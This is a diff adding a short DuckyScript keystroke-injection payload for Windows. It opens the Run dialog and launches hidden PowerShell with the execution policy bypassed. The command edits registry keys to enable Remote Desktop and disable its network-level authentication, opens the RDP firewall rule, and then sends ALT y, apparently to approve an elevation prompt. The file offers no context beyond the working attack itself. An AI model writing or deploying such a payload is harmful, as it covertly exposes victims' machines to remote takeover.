@@ -1,0 +1,11 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Set-ItemProperty
+STRING  'HKLM:\System\CurrentControlSet\Control\Terminal Server' fDenyTSConnections 0;Set-ItemProperty
+STRING  'HKLM:\System\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp'
+STRING  UserAuthentication 0;Enable-NetFirewallRule -DisplayGroup 'Remote Desktop'"
+ENTER
+DELAY 2500
+ALT y
